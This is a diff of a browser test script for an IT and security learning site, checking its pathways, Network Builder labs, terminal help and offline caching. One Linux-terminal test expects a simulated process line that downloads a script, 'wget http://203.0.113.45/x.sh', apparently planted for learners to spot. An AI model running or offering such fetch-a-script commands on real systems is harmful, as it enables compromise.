@@ -22,7 +22,7 @@ const server = createServer((req, res) => {
   res.writeHead(200, { "content-type": TYPES[extname(file)] || "application/octet-stream" }); res.end(readFileSync(file));
 }).listen(0);
 const base = `http://localhost:${server.address().port}/`;
-const exe = ["/opt/pw-browsers/chromium/chrome-linux/chrome", "/opt/pw-browsers/chromium-1194/chrome-linux/chrome"].find(existsSync);
+const exe = ["/opt/pw-browsers/chromium/chrome-linux/chrome", "/opt/pw-browsers/chromium-1194/chrome-linux/chrome", "/Applications/Google Chrome.app/Contents/MacOS/Google Chrome", "/Applications/Chromium.app/Contents/MacOS/Chromium"].find(existsSync);
 const browser = await chromium.launch(exe ? { executablePath: exe } : {});
 const labs = JSON.parse(readFileSync(new URL("../content/labs.json", import.meta.url), "utf8"));
 const problems = [];
@@ -58,13 +58,57 @@ const overflow = async (page, where) => {
 
 // 1. Key routes: every tab, a cert page, and one of each kind of activity.
 const ROUTES = ["#today", "#learn", "#missions", "#agency", "#exams", "#progress", "#news", "#cves", "#cert-network-plus", "#cert-a-plus-core-1", "#path-a-plus-core-1", "#cert-a-plus-core-2", "#path-a-plus-core-2",
-  "#feedback", "#path-soc", "#path-linux", "#path-windows", "#path-python", "#lab-tool-head", "#lesson-phishing", "#lesson-computer-anatomy", "#python", "#build", "#build-network-builder", "#build-system-builder", "#build-security-builder", "#lab-win-ps-pipeline", "#lab-win-compare", "#lab-slow-network", "#lab-vlans", "#lab-network-builder", "#mission-dhcp", "#agency-shift-01", "#subnet-calc", "#lab-port-corridor", "#lab-firewall-packet", "#lab-vishing-call"];
+  "#feedback", "#path-soc", "#path-network-engineer", "#path-ot-security", "#path-linux", "#path-windows", "#path-python", "#lab-tool-head", "#lesson-phishing", "#lesson-networking", "#lesson-computer-anatomy", "#python", "#build", "#build-network-builder", "#build-system-builder", "#build-security-builder", "#lab-win-ps-pipeline", "#lab-win-compare", "#lab-slow-network", "#lab-vlans", "#lab-network-builder", "#mission-dhcp", "#agency-shift-01", "#subnet-calc", "#lab-port-corridor", "#lab-firewall-packet", "#lab-vishing-call"];
 for (const route of ROUTES) for (const [width, theme] of [[1280, "dark"], [390, "light"]]) {
   const page = await open(route, width, theme);
   if (!(await page.evaluate(() => (document.querySelector("main")?.innerText || "").trim().length > 40))) problems.push(`${route} @${width}: the page is empty`);
   await overflow(page, `${route} @${width}`);
   await page.close();
 }
+
+// The Hopper request journey follows the office build, makes its extra prerequisites explicit,
+// and orders the network steps before server/service details. Part 2 explains that it builds on part 1.
+await journey("Hopper journey connects the foundations and orders the request path", async () => {
+  const first = await open("#lab-finding-the-server", 390, "light");
+  const primer = first.locator(".jr-foundations");
+  if (!/same networking ideas, a different setting/i.test(await primer.innerText())) problems.push("Hopper part 1: doesn't connect the phone example to the office network the learner built");
+  if (!/introduction, not the whole prerequisite/i.test(await primer.innerText())) problems.push("Hopper part 1: doesn't distinguish the Networking lesson from the full prerequisites");
+  if (!(await primer.locator('a[href="#path-network-engineer"]').count())) problems.push("Hopper part 1: no link to the full Network Engineer learning sequence");
+  const titles = [];
+  for (let i = 0; i < 3; i++) {
+    titles.push((await first.locator("#jr-title").innerText()).trim());
+    if (i < 2) await first.locator('#jr-ch [data-go="1"]').click();
+  }
+  if (titles.join("|") !== "From a name to an address|Who has 192.168.1.1?|Hop by hop across the internet") problems.push(`Hopper part 1: unexpected opening sequence ${titles.join(" → ")}`);
+  await overflow(first, "Hopper part 1 foundations @390");
+  await first.close();
+  const second = await open("#lab-one-request", 1280, "dark");
+  const next = second.locator(".jr-foundations");
+  if (!/builds on part 1/i.test(await next.innerText())) problems.push("Hopper part 2: prerequisite bridge is missing");
+  if (!(await next.locator('a[href="#lab-finding-the-server"]').count())) problems.push("Hopper part 2: no link back to part 1");
+  await overflow(second, "Hopper part 2 foundations @1280");
+  await second.close();
+});
+
+// The redundant-switch teaching scenario: inspect the calculated roles, break a forwarding uplink,
+// and confirm the alternate port becomes the root port in the live Network Builder.
+await journey("STP loop prevention and recovery", async () => {
+  const page = await open("#build-network-builder", 1280, "dark");
+  await page.click('[data-mode="free"]');
+  await page.selectOption("#nb-scenario", "redundant");
+  await page.click("#nb-load");
+  await page.waitForSelector(".nb-stp-summary");
+  if (!/Root bridge: S1/.test(await page.locator(".nb-stp-summary").innerText())) problems.push("STP: root bridge S1 wasn't shown");
+  if (!/S3 Gi0\/2 is an alternate port/.test(await page.locator(".nb-stp-summary").innerText())) problems.push("STP: alternate port wasn't explained");
+  if (!(await page.locator(".nv-stp-tag").count())) problems.push("STP: the blocked physical link wasn't labelled in the diagram");
+  await page.click('[data-stp-inspect="S3"]');
+  if (!/alternate\s+blocking/.test(await page.locator("#nb-out").innerText())) problems.push("STP: switch CLI didn't show the alternate blocking port");
+  await page.locator('.nv-dev[data-node="S1"]').click();
+  await page.locator('[data-port="Gi0/2"][data-pk="shutdown"]').check();
+  await page.click('[data-stp-inspect="S3"]');
+  if (!/root\s+forwarding/.test(await page.locator("#nb-out").innerText())) problems.push("STP: alternate port wasn't promoted after the forwarding uplink failed");
+  await page.close();
+});
 
 // Signature features: the thing that makes each of these pages worth visiting must still be there. A rewrite once
 // dropped the VLAN lab's live colour-coded diagram and addressing table (10 Nov) and nothing noticed until the owner
@@ -88,16 +132,20 @@ const SIGNATURE = {
   "#lab-sqli-log": [".ln-anat .ln-p"],
   "#lab-permissions": ["#pm-anat .pm-big", "#pm-now [data-nowhint]", "#pm-matrix table", ".pm-bits", "#pm-tasks li"],
   "#lab-network-builder": ["main svg"],
+  "#lab-finding-the-server": [".jr-foundations", ".jr-foundation-note", '.jr-foundation-links a[href="#path-network-engineer"]', '.jr-foundation-links a[href="#lesson-networking"]', '.jr-foundation-links a[href="#build-network-builder"]'],
+  "#lab-one-request": [".jr-foundations", ".jr-foundation-note", '.jr-foundation-links a[href="#lab-finding-the-server"]'],
   "#lab-firewall-packet": ["#fwg-chip", ".fwg-rule"],
   "#lab-telnet-ssh": ["#tap-svg", "#tap-go"],
   "#lab-sqli-shop": [".bw #ws-u", "#sq-behind", "#sq-safe"],
   "#lab-malware-tree": [".pt-node", "#lab-pre"],
-  "#lesson-networking": [".flow.is-route .route-slab", ".route-lit"],
+  "#lesson-networking": [".flow .flow-stage", ".flow-node"],
   "#lesson-zero-day": [".zd-svg", "#zd-n"],
   "#lesson-attack-models": [".kc-chain", "[data-run]"],
   "#lesson-ransomware": ["main .xpl"],
   "#lesson-computer-anatomy": [".pc-shot img", ".pc-pin", ".pc-detail", ".pc-part-list"],
-  "#missions": [".pr-feature .lcard", ".pr-feature .pr-feature-go"],
+  "#missions": [".pr-feature .lcard", ".pr-feature .pr-feature-go", ".pr-journeys a[href=\"#path-it-support\"]", ".pr-journeys a[href=\"#path-attack-defence\"]", ".pr-journeys a[href=\"#path-network-engineer\"]", ".pr-journeys a[href=\"#path-soc\"]", ".pr-journeys a[href=\"#path-ot-security\"]"],
+  "#path-attack-defence": [".steps li", "text=Optional learning path", "#leads-h"],
+  "#path-ot-security": [".steps li", "text=Optional learning path", "#leads-h"],
   "#exams": [".xdials .xdial svg"],
   "#learn": [".lmap .lmap-stop", ".lmap-head .btn", "#lessons-top", "#lgrid .lcard"],
   "#build": [".build-grid .build-card", ".build-card .btn.brand"],
@@ -106,7 +154,7 @@ const SIGNATURE = {
   "#build-security-builder": [".secb-machine", "#secb-check-list", "#secb-test"],
   "#lab-win-ps-pipeline": ["#t-pr .pm-seg", "#t-now", "#t-tasks li", "#t-in"],
   "#lab-win-compare": ["#t-pr .pm-seg", "#t-now", "#t-tasks li", "#t-in"],
-  "#today": [".home-hero .hh-screen", ".home-hero .hm-frame .hm-glass"],
+  "#today": [".home-hero .hh-screen", ".home-hero .hm-frame .hm-glass", ".home-build", '.home-build a[href="#build"]', '.home-build a[href="#build-network-builder"]'],
 };
 await journey("signature features", async () => {
   for (const [route, sels] of Object.entries(SIGNATURE)) {
@@ -119,12 +167,58 @@ await journey("signature features", async () => {
   }
 });
 
-await journey("tool paths and shifts start shut", async () => {
-  for (const [route, text] of [["#lab-tool-head", "stays shut until the one before it is done"], ["#agency-shift-02", "opens once you have worked your first shift"]]) {
-    const page = await open(route, 1280, "dark", null);
-    if (!(await page.locator("main").innerText()).includes(text)) problems.push(`${route}: a new learner should find it shut`);
+// 5 Dec audit: tool paths kept their order everywhere, so the A+ Core 2 route stopped at stop 2. Now a tool stop waits
+// only for someone walking its own path; from another route, an exam page or a link it opens with a "recommended first"
+// note. Every Agency shift is open from the start, with shift 1 marked as the place to start.
+await journey("tool path stops keep their order on the path, and open with a note from elsewhere", async () => {
+  const onTrail = async (trail, route) => {
+    const page = await open("#path-" + trail, 1280, "dark", null);
+    await page.evaluate(t => sessionStorage.setItem("pn-trail", t), trail);
+    await page.goto(base + route); await page.waitForTimeout(600);
+    return page;
+  };
+  let page = await onTrail("linux", "#lab-tool-head");
+  if (!(await page.locator("main").innerText()).includes("stays shut until the one before it is done")) problems.push("#lab-tool-head: on the Linux path, a later stop should wait for the one before it");
+  await page.close();
+  for (const route of ["#lab-win-ip", "#lab-win-ps-users", "#lab-tool-grep"]) {
+    page = await onTrail("a-plus-core-2", route);
+    const text = await page.locator("main").innerText();
+    if (text.includes("stays shut")) problems.push(`${route}: shut on the A+ Core 2 route`);
+    if (!(await page.locator(".soft-gate a").count())) problems.push(`${route}: no "recommended first" note from the A+ Core 2 route`);
+    if (!(await page.locator(".term-shell").count())) problems.push(`${route}: the terminal didn't open from the A+ Core 2 route`);
     await page.close();
   }
+  page = await open("#lab-tool-py-count", 390, "light", null);
+  if ((await page.locator("main").innerText()).includes("stays shut")) problems.push("#lab-tool-py-count: shut when opened from Practise");
+  await page.close();
+  page = await open("#agency-shift-02", 1280, "dark", null);
+  if ((await page.locator("main").innerText()).includes("opens once")) problems.push("#agency-shift-02: shut for a new learner (every shift is open)");
+  await page.close();
+  page = await open("#agency", 1280, "dark", null);
+  if (!/Start here/.test(await page.locator(".ag-rota").innerText())) problems.push("#agency: the rota doesn't say where to start");
+  await page.close();
+});
+
+await journey("each tab's own name is an address", async () => {
+  for (const [route, h1] of [["#practise", "Practise by doing"], ["#practice", "Practise by doing"], ["#home", "LEARN IT"]]) {
+    const page = await open(route, 390, "light", null);
+    if (!(await page.locator("main h1").first().innerText()).toUpperCase().includes(h1.toUpperCase())) problems.push(`${route}: didn't open its tab`);
+    await page.close();
+  }
+});
+
+await journey("a newcomer gets one start on Practise and named starts on Learn", async () => {
+  const page = await open("#missions", 390, "dark", null);
+  const heads = await page.locator("main h2").allInnerTexts();
+  if (heads.filter(t => /start here/i.test(t)).length !== 1) problems.push(`#missions: expected one "Start here", got ${JSON.stringify(heads)}`);
+  const journeys = await page.locator(".pr-journeys a").evaluateAll(as => as.map(a => a.getAttribute("href")));
+  if (journeys[0] !== "#path-it-support") problems.push(`#missions: journeys should open with IT Support, got ${journeys}`);
+  if (await page.locator(".pr-start[open]").count()) problems.push("#missions: the other tracks' picks should start folded");
+  await page.close();
+  const learn = await open("#learn", 390, "dark", null);
+  if (!/^new to it\?/i.test((await learn.locator(".lmap-head .btn").innerText()).trim())) problems.push("#learn: a fresh learner's map button should say who it is for");
+  if (!/New to security\?/.test(await learn.locator(".learn-start").innerText())) problems.push("#learn: the basics link should say who it is for");
+  await learn.close();
 });
 
 await journey("a new visitor can clock in to the first shift", async () => {
@@ -169,12 +263,27 @@ await journey("Security Builder restores saved controls and blocks RDP", async (
 });
 await journey("Linux terminal returns to its learning path", async () => {
   const page = await open("#path-linux", 1280, "dark");
-  await page.locator('a[href="#lab-tool-move"]').first().click();
+  await page.locator('a[href="#lab-linux-terminal"]').first().click();
   await page.waitForSelector("#t-in");
   const back = page.locator("#lab-root .view-head a.link-btn");
   if (!(await back.innerText()).includes("Linux")) problems.push("Linux terminal: back link does not name the Linux path");
   await back.click();
   await page.waitForFunction(() => location.hash === "#path-linux");
+  await page.close();
+});
+await journey("Linux terminal teaches commands before using them", async () => {
+  const page = await open("#lab-tool-ps", 1280, "dark");
+  const input = page.locator("#t-in"), output = page.locator("#t-out");
+  await input.fill("help"); await input.press("Enter");
+  await page.waitForFunction(() => document.querySelector("#t-out")?.textContent.includes("Type help <command>"));
+  await input.fill("help ps"); await input.press("Enter");
+  await page.waitForFunction(() => document.querySelector("#t-out")?.textContent.includes("A process is a program that is currently running"));
+  const lesson = await output.innerText();
+  if (!lesson.includes("PID") || !lesson.includes("controlling terminal") || !lesson.includes("ps aux | grep sshd")) problems.push("Linux terminal: help ps is missing option or output explanations");
+  await input.fill("ps aux | grep wget"); await input.press("Enter");
+  await page.waitForFunction(() => document.querySelector("#t-out")?.textContent.includes("wget http://203.0.113.45/x.sh"));
+  await input.fill("help pipe"); await input.press("Enter");
+  await page.waitForFunction(() => document.querySelector("#t-out")?.textContent.includes("output from the command on its left"));
   await page.close();
 });
 await journey("Windows terminal returns to its learning path", async () => {
@@ -227,6 +336,30 @@ await journey("Python workshop runs learner code, input and debugging", async ()
   await page.locator("#py-check").click();
   if (!(await page.locator("#py-feedback").innerText()).includes("Step complete")) problems.push("Python debugging: corrected code did not complete the exercise");
   await page.close();
+});
+
+// Read a line: each labelled field is a real button that finds its value in the CLI.
+await journey("Read a line links selected fields to the CLI", async () => {
+  for (const width of [1280, 390]) {
+    const page = await open("#lab-sqli-log", width, "dark");
+    const parts = page.locator("#lab-anat [data-anat-part]");
+    await parts.first().waitFor();
+    if (await parts.count() < 2) problems.push("Read a line @" + width + ": expected several selectable fields");
+    // A selection must clear an active filter, otherwise the corresponding source line can remain hidden.
+    await page.locator("#lab-f").fill("no-such-log-value-should-match");
+    await parts.nth(0).click();
+    if (await page.locator("#lab-f").inputValue() !== "") problems.push("Read a line @" + width + ": selecting a field did not clear the log filter");
+    if (await parts.nth(0).getAttribute("aria-pressed") !== "true") problems.push("Read a line @" + width + ": selected field is not announced as pressed");
+    if (!(await page.locator("#lab-pre mark").count())) problems.push("Read a line @" + width + ": selected value was not highlighted in the CLI");
+    await parts.nth(1).click();
+    if (await parts.nth(0).getAttribute("aria-pressed") !== "false" || await parts.nth(1).getAttribute("aria-pressed") !== "true") problems.push("Read a line @" + width + ": changing fields did not move the selected state");
+    await parts.nth(1).click();
+    if (await parts.nth(1).getAttribute("aria-pressed") !== "false" || await page.locator("#lab-pre mark").count()) problems.push("Read a line @" + width + ": clicking the selected field again did not clear the highlight");
+    await parts.nth(0).focus(); await page.keyboard.press("Enter");
+    if (await parts.nth(0).getAttribute("aria-pressed") !== "true") problems.push("Read a line @" + width + ": keyboard activation did not select a field");
+    await overflow(page, "Read a line @" + width);
+    await page.close();
+  }
 });
 
 // Keyboard accessibility: the first Tab reveals the skip link and Enter moves focus to main.
@@ -345,6 +478,53 @@ await journey("work shift-01", async () => {
   await page.close();
 });
 
+// Network Engineer is a guided career journey: the opening lesson is available, later stops stay closed,
+// and finishing that lesson opens the Network Builder as the next practical step.
+await journey("Network Engineer pathway opens one connected stop at a time", async () => {
+  const page = await open("#path-network-engineer", 1280, "dark", null);
+  const rows = page.locator(".steps > li");
+  if (await rows.count() !== 23) problems.push(`Network Engineer: expected 23 stops, found ${await rows.count()}`);
+  if (!(await rows.nth(0).locator('a[href="#lesson-networking"]').count())) problems.push("Network Engineer: the first stop is not the networking introduction");
+  if (await rows.nth(1).locator("a").count()) problems.push("Network Engineer: Network Builder opened before the first lesson was completed");
+  await page.close();
+  const started = { xp: 0, done: { networking: "2026-12-01" }, labs: {}, missions: {}, agency: {}, paths: {} };
+  const next = await open("#path-network-engineer", 390, "light", started);
+  if (!(await next.locator('.steps > li').nth(1).locator('a[href="#lab-network-builder"]').count())) problems.push("Network Engineer: completing the introduction did not open Network Builder");
+  if (await next.locator('.steps > li').nth(2).locator("a").count()) problems.push("Network Engineer: later practical work opened before Network Builder was complete");
+  await overflow(next, "Network Engineer pathway @390");
+  await next.close();
+});
+
+// The guided Network Builder course, rather than optional Free build goals, completes the pathway's second stop.
+await journey("Network Engineer guided course unlocks the next chapter", async () => {
+  const started = { xp: 0, done: { networking: "2026-12-01" }, labs: {}, missions: {}, agency: {}, paths: {} };
+  const page = await open("#path-network-engineer", 1280, "dark", started);
+  await page.evaluate(() => { for (const k of ["pn-nb-course-v2", "pn-nb-course-complete-v2", "pn-netbuilder", "pn-nb-mode"]) localStorage.removeItem(k); });
+  await page.locator('.steps > li').nth(1).locator('a[href="#lab-network-builder"]').click();
+  await page.waitForSelector('#nb-course [data-c="do"]', { timeout: 15000 });
+  for (let i = 0; i < 40; i++) {
+    if (await page.locator("#nb-course").innerText().then(t => t.includes("Course finished"))) break;
+    await page.locator('#nb-course [data-c="do"]').click();
+    await page.waitForSelector('#nb-course [data-c="next"]', { timeout: 5000 });
+    await page.locator('#nb-course [data-c="next"]').click();
+  }
+  if (!(await page.locator("#nb-course").innerText()).includes("Course finished")) problems.push("Network Engineer: guided Network Builder course did not finish");
+  if (await page.evaluate(() => localStorage.getItem("pn-nb-course-complete-v2")) !== "1") problems.push("Network Engineer: finishing the guided course did not save its completion marker");
+  await page.locator('#nb-svg [data-node="S1"]').click();
+  await page.locator('#nb-side [data-tab="console"]').click();
+  if (!(await page.locator("#nb-out").innerText()).includes("Mac Address Table")) problems.push("Network Builder: the guided MAC-learning step did not show the switch MAC table in the CLI");
+  await page.locator('#nb-svg [data-node="PC1"]').click();
+  await page.locator('#nb-side [data-tab="console"]').click();
+  if (!(await page.locator("#nb-out").innerText()).includes("192.168.1.20")) problems.push("Network Builder: the guided ARP-cache step did not show PC2's local IP-to-MAC mapping");
+  const back = page.locator('#nb-course a.btn[href="#path-network-engineer"]');
+  if (!(await back.count())) problems.push("Network Builder: course completion does not offer a direct return to the Network Engineer pathway");
+  else await back.click();
+  await page.waitForFunction(() => location.hash === "#path-network-engineer");
+  await page.waitForSelector('.steps[data-trail="network-engineer"]');
+  if (!(await page.locator('.steps[data-trail="network-engineer"] > li').nth(2).locator('a[href="#lab-cable-wiring"]').count())) problems.push("Network Engineer: completing the guided course did not unlock cable practice");
+  await page.close();
+});
+
 // 4. "Learn the basics" puts you on a route: the bar shows the stop, going deeper keeps it, and Next stop moves along it.
 await journey("route", async () => {
   const page = await open("", 390, "dark");
@@ -426,7 +606,11 @@ await journey("no two card pictures are the same image", async () => {
 await journey("works offline after a visit", async () => {
   const ctx = await browser.newContext({ viewport: { width: 1280, height: 900 }, reducedMotion: "reduce" }), page = await ctx.newPage();
   await page.goto(base); await page.evaluate(() => localStorage.setItem("pn-hello", "1"));
-  await page.evaluate(() => navigator.serviceWorker.ready); await page.reload();
+  await page.evaluate(() => navigator.serviceWorker.ready);
+  // The stylesheet is a linked file (5 Dec, audit A3), stored when the worker installs: it must be there before the reload.
+  await page.waitForFunction(async () => !!(await caches.match(document.querySelector('link[href^="site."]')?.href || "-")), null, { timeout: 10000 })
+    .catch(() => problems.push("offline: the stylesheet wasn't stored when the worker installed"));
+  await page.reload();
   await page.goto(base + "#lesson-malware"); await page.waitForSelector(".sc-spot");  // the photo scene, and its image
   await page.waitForFunction(() => document.querySelector(".sc-photo img")?.complete);
   // The worker stores its copy after the image has loaded: wait until it's really in the cache (CI is slower).
@@ -439,6 +623,8 @@ await journey("works offline after a visit", async () => {
   await page.waitForFunction(() => document.querySelector(".sc-photo img")?.complete, null, { timeout: 8000 }).catch(() => {});
   if (!(await page.evaluate(() => document.querySelector(".sc-photo img")?.naturalWidth))) problems.push("offline: the lesson's photo didn't load from the cache");
   if (!/Malware/i.test(await page.locator("h1").first().textContent())) problems.push("offline: the lesson didn't load from the cache");
+  if (!(await page.evaluate(() => [...document.styleSheets].some(sh => /\/site\.[0-9a-f]{10}\.css$/.test(sh.href || "") && sh.cssRules.length > 100))))
+    problems.push("offline: the page lost its stylesheet");
   await ctx.close();
 });
 
